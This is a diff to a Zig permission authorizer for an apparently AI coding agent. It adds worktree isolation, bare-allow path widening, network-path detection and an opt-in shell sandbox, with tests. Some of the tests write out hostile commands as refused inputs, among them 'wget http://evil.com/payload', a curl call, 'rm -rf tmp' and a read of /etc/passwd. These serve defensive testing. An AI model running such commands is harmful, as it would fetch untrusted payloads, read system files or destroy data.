@@ -3,10 +3,53 @@ const rt = @import("zcode_runtime");
 const builtin = @import("builtin");
 const env_mod = @import("env.zig");
 const arg_parse = @import("../tools/arg_parse.zig");
+const mcp_name = @import("mcp_name.zig");
+const sandbox_settings = @import("sandbox_settings.zig");
 
 pub const Decision = struct {
     allowed: bool,
     reason: []const u8,
+    /// True when the refusal came from the worktree-isolation boundary rather
+    /// than from workspace containment or a profile rule. The caller turns it
+    /// into the documented tool error that "names the worktree and says how
+    /// to proceed", which needs both paths and therefore an allocator this
+    /// module does not have.
+    worktree_isolation: bool = false,
+};
+
+/// What counts as in-bounds for one tool call, beyond `cwd` itself.
+///
+/// Three documented rules move this boundary, and keeping them in one struct
+/// is what stops them being applied in two different orders at the two call
+/// sites that judge a tool's paths (`agent_tools.executeToolCall`'s gate and
+/// its `rewrittenArgsRefusal` re-check).
+pub const Bounds = struct {
+    /// Extra workspace roots (`--add-dir` / `/add-dir` /
+    /// `permissions.additionalDirectories`). Paths inside any of them are
+    /// in-bounds exactly like paths inside `cwd`.
+    extra_dirs: []const []const u8 = &.{},
+    /// Roots that are OUT of bounds for the file-edit tools however the rest
+    /// of the boundary reads -- the main checkout of a session isolated in a
+    /// worktree. Docs (worktrees, "How Claude Code enforces isolation"):
+    /// "Claude Code blocks an `Edit`, `Write`, or `NotebookEdit` that targets
+    /// a path in the main checkout."
+    out_of_bounds_dirs: []const []const u8 = &.{},
+    /// True when THIS call's tool carries a BARE allow rule that widens the
+    /// in-bounds set to the whole filesystem for it.
+    ///
+    /// Docs (permissions, "Allow a file tool outside the working
+    /// directories"): "With an `Edit(*)`, `Write(*)`, or `NotebookEdit(*)`
+    /// allow rule, you pre-approve the tool only in the working directories.
+    /// To pre-approve paths outside them too, write the bare name of each
+    /// tool you want, such as `Edit` or `Read`." The caller decides -- it is
+    /// the side that holds the rule store and the settings keys that take the
+    /// grant back (`permissions.blockWritesOutsideWorkingDirectories`).
+    ///
+    /// It widens containment only. The path-safety floor, the policy
+    /// `blocked_tools` list and the deny/ask rules all run elsewhere and are
+    /// untouched, which is what keeps "Some calls still aren't pre-approved,
+    /// such as writes to protected paths" true.
+    tool_unbounded_by_allow_rule: bool = false,
 };
 
 /// Lightweight recent-sandbox-violation counter that backs the prompt-line
@@ -86,6 +129,39 @@ pub fn authorizeToolYoloDirs(
     args: []const u8,
     yolo_mode: bool,
 ) Decision {
+    return authorizeToolBounds(profile, cwd, .{ .extra_dirs = extra_dirs }, tool_name, args, yolo_mode);
+}
+
+/// The full-boundary variant: every documented rule that moves the in-bounds
+/// path set for one call travels in `bounds`. `authorizeToolYoloDirs`
+/// delegates here with only `extra_dirs` set, so every existing call site and
+/// test keeps its exact behaviour.
+pub fn authorizeToolBounds(
+    profile: []const u8,
+    cwd: []const u8,
+    bounds: Bounds,
+    tool_name: []const u8,
+    args: []const u8,
+    yolo_mode: bool,
+) Decision {
+    // Worktree isolation is checked FIRST, above the yolo and
+    // `danger-full-access` bypasses, because it is not a permission: the docs
+    // describe it as enforcement a session carries ("You can't turn this
+    // check off" for the command-shape check in the same list), and a session
+    // that asked for `--worktree` asked for its main checkout to stay
+    // untouched whatever mode it later runs in. It only ever applies when a
+    // caller actually handed over an out-of-bounds root.
+    if (bounds.out_of_bounds_dirs.len > 0 and
+        isolationProtectedTool(tool_name) and
+        pathsReachInto(cwd, bounds, args))
+    {
+        return .{
+            .allowed = false,
+            .reason = "worktree isolation blocks an edit in the main checkout",
+            .worktree_isolation = true,
+        };
+    }
+
     if (yolo_mode) {
         return .{ .allowed = true, .reason = "" };
     }
@@ -94,7 +170,10 @@ pub fn authorizeToolYoloDirs(
         return .{ .allowed = true, .reason = "" };
     }
 
-    if (workspacePathRequired(tool_name) and !validateWorkspacePaths(cwd, extra_dirs, args)) {
+    if (workspacePathRequired(tool_name) and
+        !bounds.tool_unbounded_by_allow_rule and
+        !validateWorkspacePaths(cwd, bounds.extra_dirs, args))
+    {
         return .{ .allowed = false, .reason = "sandbox blocks paths outside workspace" };
     }
 
@@ -104,8 +183,8 @@ pub fn authorizeToolYoloDirs(
         }
 
         if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" })) {
-            if (!hasShellSandboxBackend(profile) and !allowLegacyUnisolatedShell()) {
-                return .{ .allowed = false, .reason = "sandbox requires an enforced shell isolation backend (sandbox-exec on macOS or bwrap on Linux). Set ZCODE_ALLOW_UNISOLATED_SHELL=1 only for unsafe legacy fallback." };
+            if (shellSandboxUnavailable(profile)) {
+                return .{ .allowed = false, .reason = shell_sandbox_unavailable_reason };
             }
             if (!isReadOnlyShell(args)) {
                 return .{ .allowed = false, .reason = "read-only sandbox blocks mutating shell commands" };
@@ -119,13 +198,17 @@ pub fn authorizeToolYoloDirs(
         if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and hasForbiddenNetworkCall(args)) {
             return .{ .allowed = false, .reason = "workspace-write sandbox blocks direct network shell calls" };
         }
-        if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and !hasShellSandboxBackend(profile) and !allowLegacyUnisolatedShell()) {
-            return .{ .allowed = false, .reason = "sandbox requires an enforced shell isolation backend (sandbox-exec on macOS or bwrap on Linux). Set ZCODE_ALLOW_UNISOLATED_SHELL=1 only for unsafe legacy fallback." };
+        if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and shellSandboxUnavailable(profile)) {
+            return .{ .allowed = false, .reason = shell_sandbox_unavailable_reason };
         }
         return .{ .allowed = true, .reason = "" };
     }
 
     if (std.mem.eql(u8, profile, "no-network")) {
+        // bench-r9: `mcp_name.isMcpToolName` covers both MCP name spellings.
+        // The `mcp::` test it replaces matched no name this tree builds, so a
+        // canonical `mcp__<server>__<tool>` call went straight through a
+        // `no-network` profile.
         if (matchesToolName(tool_name, &.{
             "mcp_invoke",
             "WebFetch",
@@ -136,11 +219,11 @@ pub fn authorizeToolYoloDirs(
             "http_request",
             "OpenPR",
             "open_pr",
-        }) or std.mem.startsWith(u8, tool_name, "mcp::")) {
+        }) or mcp_name.isMcpToolName(tool_name)) {
             return .{ .allowed = false, .reason = "no-network sandbox blocks MCP network calls" };
         }
-        if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and !hasShellSandboxBackend(profile) and !allowLegacyUnisolatedShell()) {
-            return .{ .allowed = false, .reason = "sandbox requires an enforced shell isolation backend (sandbox-exec on macOS or bwrap on Linux). Set ZCODE_ALLOW_UNISOLATED_SHELL=1 only for unsafe legacy fallback." };
+        if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and shellSandboxUnavailable(profile)) {
+            return .{ .allowed = false, .reason = shell_sandbox_unavailable_reason };
         }
         if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and hasForbiddenNetworkCall(args)) {
             return .{ .allowed = false, .reason = "no-network sandbox blocks network shell calls" };
@@ -151,10 +234,49 @@ pub fn authorizeToolYoloDirs(
     return .{ .allowed = false, .reason = "unknown sandbox profile" };
 }
 
+/// Does this profile DESCRIBE an OS-isolated shell? A property of the profile
+/// name alone and nothing else -- it does not answer whether the isolation is
+/// switched on for this session. Ask `shellSandboxActive` for that.
 pub fn requiresEnforcedShellSandbox(profile: []const u8) bool {
     return std.mem.eql(u8, profile, "read-only") or
         std.mem.eql(u8, profile, "workspace-write") or
         std.mem.eql(u8, profile, "no-network");
+}
+
+/// Will this session's Bash children really be wrapped in Seatbelt/bwrap?
+///
+/// Two conditions, and both have to hold. The profile has to describe an
+/// isolated shell (`danger-full-access` and `none` do not), and somebody has
+/// to have ASKED for the isolation -- `sandbox.enabled` in a settings file, or
+/// zcode's own `sandbox` profile named explicitly. The documented default is
+/// off ("The sandbox is off by default"), and `sandbox_settings
+/// .shellIsolationRequested` is where that sentence lives.
+///
+/// This is the predicate the shell-sandbox sites ask: whether to build a
+/// wrapped execution plan, what the `[shell_result]` contract reports, and
+/// whether a missing backend is a problem. It is NOT the predicate the tool
+/// authorizer asks about paths, mutations or network tools: those refusals are
+/// zcode's own in-process boundary, they do not depend on an OS sandbox being
+/// up, and they are unchanged by this.
+pub fn shellSandboxActive(profile: []const u8) bool {
+    if (!requiresEnforcedShellSandbox(profile)) return false;
+    return sandbox_settings.shellIsolationRequested();
+}
+
+pub const shell_sandbox_unavailable_reason =
+    "sandbox requires an enforced shell isolation backend (sandbox-exec on macOS or bwrap on Linux). Set ZCODE_ALLOW_UNISOLATED_SHELL=1 only for unsafe legacy fallback.";
+
+/// Was isolation asked for and cannot be delivered? The fail-closed case: the
+/// operator wants the shell confined, this host has no backend, and no legacy
+/// override was set, so the call is refused rather than run unconfined.
+///
+/// A session that never asked for isolation is NOT this case. Before the
+/// sandbox became opt-in, this refusal fired on any host without
+/// `sandbox-exec`/`bwrap` whatever the operator had asked for, which turned
+/// "no sandbox was wanted" into "Bash does not work here".
+pub fn shellSandboxUnavailable(profile: []const u8) bool {
+    if (!shellSandboxActive(profile)) return false;
+    return !hasShellSandboxBackend(profile) and !allowLegacyUnisolatedShell();
 }
 
 pub fn hasShellSandboxBackend(profile: []const u8) bool {
@@ -308,6 +430,163 @@ pub const path_arg_keys = [_][]const u8{
 /// drifts out of sync with `path_arg_keys`.
 pub fn pathArg(args: []const u8, key: []const u8) ?[]const u8 {
     return extractArg(args, key);
+}
+
+/// The tools a worktree-isolated session's file-edit check covers.
+///
+/// Docs (worktrees, "How Claude Code enforces isolation"): "**File edits**:
+/// Claude Code blocks an `Edit`, `Write`, or `NotebookEdit` that targets a
+/// path in the main checkout." The three other checks in that list are about
+/// a Bash/PowerShell/Monitor command's working directory and its git
+/// redirects, which are judged from command TEXT rather than from a path
+/// argument -- a different gate, not this one, so they are deliberately
+/// absent here rather than approximated.
+///
+/// `MultiEdit` is included because it is the legacy spelling of `Edit`
+/// (`permission_rules.EDIT_FAMILY_CALLS` treats the two as one family), and
+/// every dispatch synonym is listed because `matchesToolName` is exact.
+pub fn isolationProtectedTool(tool_name: []const u8) bool {
+    return matchesToolName(tool_name, &.{
+        "Write",        "write",         "file_write",
+        "Edit",         "edit",          "file_edit",
+        "MultiEdit",    "multi_edit",    "file_multi_edit",
+        "NotebookEdit", "notebook_edit",
+    });
+}
+
+/// The file tools that READ a path, as the documented
+/// outside-the-working-directories grant counts them.
+///
+/// Docs (permissions, "Allow a file tool outside the working directories"):
+/// "To pre-approve paths outside them too, write the bare name of each tool
+/// you want, such as `Edit` or `Read`" -- so the grant is not write-only, and
+/// `Read` is the name the sentence picks to say so. The read side's take-back
+/// key is `permissions.blockReadsOutsideWorkingDirectories` rather than the
+/// write one, which is why `agent_tools.bareAllowRuleWidensTool` has to tell
+/// the two sets apart instead of asking one question.
+///
+/// "the bare name of each tool you want" is per tool, so `Grep` and `Glob`
+/// are listed in their own right: a bare `Read` allow rule does NOT widen
+/// them (`Store.widensToolOutsideWorkspace` matches the canonical call name
+/// with no family substitution), it widens `Read`.
+pub fn pathReadingFileTool(tool_name: []const u8) bool {
+    return matchesToolName(tool_name, &.{
+        "Read", "read",         "file_read",
+        "Grep", "grep",         "Glob",
+        "glob", "NotebookRead", "notebook_read",
+    });
+}
+
+/// Is `path` a NETWORK path -- one that can reach another computer?
+///
+/// Docs (permissions, "Network paths"): "A network path is one that can reach
+/// another computer: on Windows, a UNC path such as `\\server\share\file`,
+/// and on macOS and Linux, a `/net` automount path such as
+/// `/net/fileserver/notes.txt`. Looking up such a path can contact the host
+/// it names." The consequence this predicate exists for is in the same list:
+/// of allow rules, "a rule doesn't pre-approve the read, including a rule for
+/// the whole tool, such as `Read`" -- which the bare-name
+/// outside-the-working-directories grant would otherwise do, and which the
+/// grant's own section names as an exception ("Some calls still aren't
+/// pre-approved, such as writes to protected paths and reads from network
+/// paths").
+///
+/// Both shapes are recognised on every platform rather than per target. A
+/// double-separator prefix is a UNC path on Windows and an
+/// implementation-defined authority on POSIX, and a `/net` automount is a
+/// convention rather than a kernel feature -- so the host-reaching reading is
+/// the fail-closed one in both directions, and the cost of being wrong is one
+/// permission prompt.
+pub fn isNetworkPath(path: []const u8) bool {
+    const sep = struct {
+        fn is(c: u8) bool {
+            return c == '/' or c == '\\';
+        }
+    };
+    if (path.len >= 3 and sep.is(path[0]) and sep.is(path[1]) and !sep.is(path[2])) return true;
+    if (std.mem.eql(u8, path, "/net") or std.mem.eql(u8, path, "\\net")) return true;
+    return std.mem.startsWith(u8, path, "/net/") or std.mem.startsWith(u8, path, "\\net\\");
+}
+
+/// Does any path argument of this call name a network path
+/// (`isNetworkPath`)? Read through the one `path_arg_keys`/`extractArg` pair
+/// every other containment question uses, so the gate cannot be handed a
+/// path the dispatcher would open under a spelling it did not look at.
+pub fn callNamesNetworkPath(args: []const u8) bool {
+    for (path_arg_keys) |key| {
+        const value = extractArg(args, key) orelse continue;
+        if (isNetworkPath(std.mem.trim(u8, value, " \t\"'"))) return true;
+    }
+    return false;
+}
+
+/// True when any path argument of the call reaches into one of
+/// `bounds.out_of_bounds_dirs` from OUTSIDE the session's own directories.
+///
+/// The mirror image of `validateWorkspacePaths`: that asks "is every path
+/// inside the workspace", this asks "does any path reach into a root that is
+/// off limits". A relative path is resolved against `cwd` exactly as
+/// containment resolves it, so `Write(file_path="../main/x")` from inside the
+/// worktree is seen for what it is.
+///
+/// The workspace wins over the protected root, and it has to: the DEFAULT
+/// worktree location is a directory under the repository root, so the
+/// worktree is itself "a path in the main checkout" by prefix. Reading the
+/// check the other way round would refuse every edit an isolated session
+/// makes, including the ones it exists to allow.
+fn pathsReachInto(cwd: []const u8, bounds: Bounds, args: []const u8) bool {
+    for (path_arg_keys) |key| {
+        const value = extractArg(args, key) orelse continue;
+        if (pathReachesInto(cwd, bounds.extra_dirs, bounds.out_of_bounds_dirs, value)) return true;
+    }
+    return false;
+}
+
+/// The per-path half of `pathsReachInto`, for a caller that finds its paths
+/// somewhere other than a tool's argument blob.
+///
+/// `core/worktree_isolation.zig` reads a path out of COMMAND TEXT (`git -C
+/// <path>`, `cd <path>`, `GIT_DIR=<path>`), so it cannot reuse the argument
+/// scan above -- but it must resolve and judge the path identically, including
+/// the workspace-wins rule documented there, or the git-redirect check and the
+/// file-edit check would disagree about where the worktree ends.
+pub fn pathReachesInto(
+    cwd: []const u8,
+    extra_dirs: []const []const u8,
+    out_of_bounds_dirs: []const []const u8,
+    raw_path: []const u8,
+) bool {
+    // Inside the worktree (or an explicitly added directory) -> in bounds.
+    if (pathWithinWorkspace(cwd, extra_dirs, raw_path)) return false;
+    return pathWithinAnyRoot(cwd, out_of_bounds_dirs, raw_path);
+}
+
+fn pathWithinAnyRoot(cwd: []const u8, roots: []const []const u8, raw_path: []const u8) bool {
+    if (roots.len == 0) return false;
+    const path = std.mem.trim(u8, raw_path, " \t\"'");
+    if (path.len == 0) return false;
+
+    var tilde_buf: [std.fs.max_path_bytes]u8 = undefined;
+    const expanded = switch (expandTildePrefix(&tilde_buf, path)) {
+        .not_tilde => path,
+        .expanded => |abs| abs,
+        // Fail closed in the direction this predicate means: a `~` we cannot
+        // resolve is not something we can prove stays OUT of the protected
+        // checkout either, so treat it as reaching in.
+        .unresolvable => return true,
+    };
+
+    var norm_buf: [std.fs.max_path_bytes * 4]u8 = undefined;
+    var norm_fba = std.heap.FixedBufferAllocator.init(&norm_buf);
+    const canonical = if (std.fs.path.isAbsolute(expanded))
+        std.fs.path.resolve(norm_fba.allocator(), &.{expanded}) catch return true
+    else
+        std.fs.path.resolve(norm_fba.allocator(), &.{ cwd, expanded }) catch return true;
+
+    for (roots) |root| {
+        if (absolutePathWithinRoot(root, canonical)) return true;
+    }
+    return false;
 }
 
 fn validateWorkspacePaths(cwd: []const u8, extra_dirs: []const []const u8, args: []const u8) bool {
@@ -689,6 +968,17 @@ test "no-network blocks mcp_invoke" {
     try testing.expect(!d.allowed);
 }
 
+test "bench-r9: no-network blocks a canonical mcp__<server>__<tool> call, not just the legacy spelling" {
+    // Regression: the gate tested `startsWith(name, "mcp::")` alone, and
+    // every MCP tool name this tree builds is `mcp__<server>__<tool>` -- so
+    // the one spelling a real call arrives with went straight through a
+    // `no-network` profile. Fail-closed is the only acceptable direction here.
+    const canonical = authorizeTool("no-network", "/repo", "mcp__bench__echo", "text=hi");
+    try testing.expect(!canonical.allowed);
+    const legacy = authorizeTool("no-network", "/repo", "mcp::bench::echo", "text=hi");
+    try testing.expect(!legacy.allowed);
+}
+
 test "no-network allows file_read" {
     const d = authorizeTool("no-network", "/repo", "file_read", "path=/repo/src/main.zig");
     try testing.expect(d.allowed);
@@ -750,6 +1040,81 @@ test "strict shell sandbox is required for sandboxed shell profiles" {
     try testing.expect(requiresEnforcedShellSandbox("workspace-write"));
     try testing.expect(requiresEnforcedShellSandbox("no-network"));
     try testing.expect(!requiresEnforcedShellSandbox("danger-full-access"));
+}
+
+test "the OS shell sandbox is off until something asks for it" {
+    // Docs (sandboxing): "The sandbox is off by default. To turn it on, run
+    // `/sandbox` in a session ... or set `sandbox.enabled` to `true` in a
+    // settings file". zcode used to wrap every Bash child regardless, which
+    // is how a documented read-only command (`ps aux`) became impossible to
+    // run: `/bin/ps` is set-uid root and Seatbelt refuses to exec a set-uid
+    // binary categorically.
+    sandbox_settings.resetForTesting();
+    defer sandbox_settings.resetForTesting();
+
+    for ([_][]const u8{ "read-only", "workspace-write", "no-network" }) |profile| {
+        // The profile still DESCRIBES an isolated shell...
+        try testing.expect(requiresEnforcedShellSandbox(profile));
+        // ...and nothing switched it on, so no child is wrapped.
+        try testing.expect(!shellSandboxActive(profile));
+    }
+
+    // The documented switch.
+    sandbox_settings.installForTesting(.{ .enabled = true });
+    try testing.expect(shellSandboxActive("workspace-write"));
+    try testing.expect(shellSandboxActive("read-only"));
+    try testing.expect(shellSandboxActive("no-network"));
+    // It cannot conjure isolation out of a profile that has none to switch on.
+    try testing.expect(!shellSandboxActive("danger-full-access"));
+    try testing.expect(!shellSandboxActive("none"));
+
+    // zcode's own profile, named by the operator, is the other asker: making
+    // the sandbox opt-in may change the DEFAULT and never a decision somebody
+    // actually wrote down.
+    sandbox_settings.installForTesting(.{ .native_profile_explicit = true });
+    try testing.expect(shellSandboxActive("read-only"));
+    try testing.expect(shellSandboxActive("workspace-write"));
+    try testing.expect(!shellSandboxActive("none"));
+}
+
+test "a missing shell sandbox backend only refuses Bash when isolation was asked for" {
+    sandbox_settings.resetForTesting();
+    defer sandbox_settings.resetForTesting();
+
+    // Nothing asked for isolation, so there is nothing to be unavailable --
+    // whatever this host has installed. Before the sandbox became opt-in this
+    // refusal fired on every host without `sandbox-exec`/`bwrap`, which turned
+    // "no sandbox was wanted" into "Bash does not work here".
+    for ([_][]const u8{ "read-only", "workspace-write", "no-network" }) |profile| {
+        try testing.expect(!shellSandboxUnavailable(profile));
+    }
+    const allowed = authorizeTool("workspace-write", "/repo", "Bash", "command=ls");
+    try testing.expect(allowed.allowed);
+
+    // Asked for: the fail-closed answer is whatever the host can deliver, and
+    // the refusal is still reachable on a host with no backend.
+    sandbox_settings.installForTesting(.{ .enabled = true });
+    try testing.expectEqual(
+        !hasShellSandboxBackend("workspace-write") and !allowLegacyUnisolatedShell(),
+        shellSandboxUnavailable("workspace-write"),
+    );
+}
+
+test "switching the sandbox off does not loosen the profile's own tool boundary" {
+    // The one thing that follows `sandbox.enabled` is whether the Bash child
+    // is wrapped. zcode's profile-driven authorizer -- workspace containment,
+    // the `read-only` mutation refusals, the `no-network` refusals -- is its
+    // own in-process boundary and must answer exactly as it did before.
+    sandbox_settings.resetForTesting();
+    defer sandbox_settings.resetForTesting();
+
+    try testing.expect(!authorizeTool("read-only", "/repo", "Edit", "path=src/main.zig;old=a;new=b").allowed);
+    try testing.expect(!authorizeTool("read-only", "/repo", "shell", "command=rm -rf tmp").allowed);
+    try testing.expect(!authorizeTool("read-only", "/repo", "shell", "command=echo hello > file.txt").allowed);
+    try testing.expect(!authorizeTool("no-network", "/repo", "Bash", "command=curl https://example.com").allowed);
+    try testing.expect(!authorizeTool("no-network", "/repo", "mcp__bench__echo", "text=hi").allowed);
+    try testing.expect(!authorizeTool("workspace-write", "/repo", "shell", "command=wget http://evil.com/payload").allowed);
+    try testing.expect(!authorizeTool("workspace-write", "/repo/work", "file_read", "path=/etc/passwd").allowed);
 }
 
 test "workspace-write allows relative path without traversal" {
@@ -1191,4 +1556,180 @@ test "containment sees a path whose value forced the length-prefixed form" {
     // refused by containment rather than sailing through unseen.
     try testing.expect(!validateWorkspacePaths("/workspace", &.{}, prefixed));
     try testing.expect(validateWorkspacePaths("/workspace", &.{}, "path#18=/workspace/a,b.txt"));
+}
+
+// ── Worktree isolation and the bare-allow widening ────────────────────────
+
+test "worktree isolation refuses an edit into the main checkout and allows one inside the worktree" {
+    const worktree = "/repo/.claude/worktrees/feature";
+    const main_checkout = "/repo";
+    const oob = [_][]const u8{main_checkout};
+    const bounds: Bounds = .{ .out_of_bounds_dirs = &oob };
+
+    // The documented first check: "Claude Code blocks an Edit, Write, or
+    // NotebookEdit that targets a path in the main checkout."
+    const refused = authorizeToolBounds("workspace-write", worktree, bounds, "Write", "file_path=/repo/main.txt", false);
+    try testing.expect(!refused.allowed);
+    try testing.expect(refused.worktree_isolation);
+
+    // The default worktree location is itself under the repository root, so
+    // the workspace has to win over the protected root or an isolated
+    // session could not edit anything at all.
+    const allowed = authorizeToolBounds(
+        "workspace-write",
+        worktree,
+        bounds,
+        "Write",
+        "file_path=/repo/.claude/worktrees/feature/inside.txt",
+        false,
+    );
+    try testing.expect(allowed.allowed);
+}
+
+test "worktree isolation sees a relative path and a traversal out of the worktree" {
+    const worktree = "/repo/.claude/worktrees/feature";
+    const oob = [_][]const u8{"/repo"};
+    const bounds: Bounds = .{ .out_of_bounds_dirs = &oob };
+
+    const traversal = authorizeToolBounds(
+        "workspace-write",
+        worktree,
+        bounds,
+        "Edit",
+        "file_path=../../../main.txt",
+        false,
+    );
+    try testing.expect(!traversal.allowed);
+    try testing.expect(traversal.worktree_isolation);
+
+    const relative_inside = authorizeToolBounds("workspace-write", worktree, bounds, "Edit", "file_path=inside.txt", false);
+    try testing.expect(relative_inside.allowed);
+}
+
+test "worktree isolation outranks yolo and danger-full-access" {
+    const oob = [_][]const u8{"/repo"};
+    const bounds: Bounds = .{ .out_of_bounds_dirs = &oob };
+
+    // Isolation is enforcement a `--worktree` session carries, not a
+    // permission tier a bypass mode can step over.
+    const yolo = authorizeToolBounds("workspace-write", "/wt", bounds, "Write", "file_path=/repo/x", true);
+    try testing.expect(!yolo.allowed);
+    try testing.expect(yolo.worktree_isolation);
+
+    const full = authorizeToolBounds("danger-full-access", "/wt", bounds, "Write", "file_path=/repo/x", false);
+    try testing.expect(!full.allowed);
+}
+
+test "worktree isolation covers only the file-edit tools" {
+    const oob = [_][]const u8{"/repo"};
+    const bounds: Bounds = .{ .out_of_bounds_dirs = &oob };
+
+    for ([_][]const u8{ "Write", "write", "file_write", "Edit", "MultiEdit", "NotebookEdit", "notebook_edit" }) |name| {
+        try testing.expect(isolationProtectedTool(name));
+    }
+    // The command-shaped checks (working directory, git redirects, command
+    // shape) are judged from command TEXT by a different gate.
+    for ([_][]const u8{ "Bash", "shell", "Read", "Grep", "Glob", "ListDir" }) |name| {
+        try testing.expect(!isolationProtectedTool(name));
+    }
+
+    // A Read of the main checkout is not one of the four isolation checks.
+    // Ordinary workspace containment still has its say (it refuses the path
+    // for being outside the worktree), but the refusal must not be the
+    // isolation boundary's.
+    const read = authorizeToolBounds("workspace-write", "/repo/.claude/worktrees/f", bounds, "Read", "file_path=/repo/main.txt", false);
+    try testing.expect(!read.worktree_isolation);
+
+    // And with a bare `Read` allow rule widening containment, the same read
+    // goes through: isolation does not stand in its way.
+    const widened = authorizeToolBounds(
+        "workspace-write",
+        "/repo/.claude/worktrees/f",
+        .{ .out_of_bounds_dirs = &oob, .tool_unbounded_by_allow_rule = true },
+        "Read",
+        "file_path=/repo/main.txt",
+        false,
+    );
+    try testing.expect(widened.allowed);
+}
+
+test "an empty out-of-bounds set leaves every decision exactly as it was" {
+    const with_empty = authorizeToolBounds("workspace-write", "/repo", .{}, "Write", "file_path=/repo/x", false);
+    const legacy = authorizeToolYoloDirs("workspace-write", "/repo", &.{}, "Write", "file_path=/repo/x", false);
+    try testing.expectEqual(legacy.allowed, with_empty.allowed);
+    try testing.expect(!with_empty.worktree_isolation);
+}
+
+test "only a bare allow rule widens containment past the working directories" {
+    // `Write(*)`: containment still refuses the outside path.
+    const narrow = authorizeToolBounds("workspace-write", "/repo", .{}, "Write", "file_path=/elsewhere/outside.txt", false);
+    try testing.expect(!narrow.allowed);
+    try testing.expectEqualStrings("sandbox blocks paths outside workspace", narrow.reason);
+
+    // Bare `Write`: "To pre-approve paths outside them too, write the bare
+    // name of each tool you want."
+    const wide = authorizeToolBounds(
+        "workspace-write",
+        "/repo",
+        .{ .tool_unbounded_by_allow_rule = true },
+        "Write",
+        "file_path=/elsewhere/outside.txt",
+        false,
+    );
+    try testing.expect(wide.allowed);
+}
+
+test "the bare-allow widening does not reach past the worktree isolation boundary" {
+    const oob = [_][]const u8{"/repo"};
+    const decision = authorizeToolBounds(
+        "workspace-write",
+        "/wt",
+        .{ .out_of_bounds_dirs = &oob, .tool_unbounded_by_allow_rule = true },
+        "Write",
+        "file_path=/repo/main.txt",
+        false,
+    );
+    try testing.expect(!decision.allowed);
+    try testing.expect(decision.worktree_isolation);
+}
+
+test "bench-r21: isNetworkPath recognises both documented shapes and nothing else" {
+    // "on Windows, a UNC path such as `\\server\share\file`, and on macOS
+    // and Linux, a `/net` automount path such as `/net/fileserver/notes.txt`".
+    // An ordinary local path is not one, and neither is a name that merely
+    // starts with the same letters, nor a root with no host after it.
+    const path_cases = [_]struct { p: []const u8, want: bool }{
+        .{ .p = "/net/fileserver/notes.txt", .want = true },
+        .{ .p = "/net", .want = true },
+        .{ .p = "//fileserver/share/file", .want = true },
+        .{ .p = "\\\\fileserver\\share\\file", .want = true },
+        .{ .p = "\\net\\fileserver\\notes.txt", .want = true },
+        .{ .p = "/network/notes.txt", .want = false },
+        .{ .p = "/nets/notes.txt", .want = false },
+        .{ .p = "/Users/u/notes.txt", .want = false },
+        .{ .p = "notes.txt", .want = false },
+        .{ .p = "///", .want = false },
+        .{ .p = "", .want = false },
+    };
+    for (path_cases) |c| {
+        try testing.expectEqual(c.want, isNetworkPath(c.p));
+    }
+
+    // Read through the one `path_arg_keys`/`extractArg` pair containment
+    // itself reads, so the two see a call's path under exactly the same
+    // spellings -- including the quoted form and the synonyms.
+    const call_cases = [_]struct { args: []const u8, want: bool }{
+        .{ .args = "file_path=/net/fs/notes.txt", .want = true },
+        .{ .args = "path=/net/fs", .want = true },
+        .{ .args = "notebook_path=\"//fs/share/nb.ipynb\"", .want = true },
+        .{ .args = "content=x;file_path=/net/fs/notes.txt", .want = true },
+        .{ .args = "file_path=/repo/notes.txt", .want = false },
+        .{ .args = "file_path=/network/notes.txt", .want = false },
+        // Not a path argument at all: a command that merely mentions one is
+        // the Bash gate's business, not containment's.
+        .{ .args = "command=ls /net/fs", .want = false },
+    };
+    for (call_cases) |c| {
+        try testing.expectEqual(c.want, callNamesNetworkPath(c.args));
+    }
 }
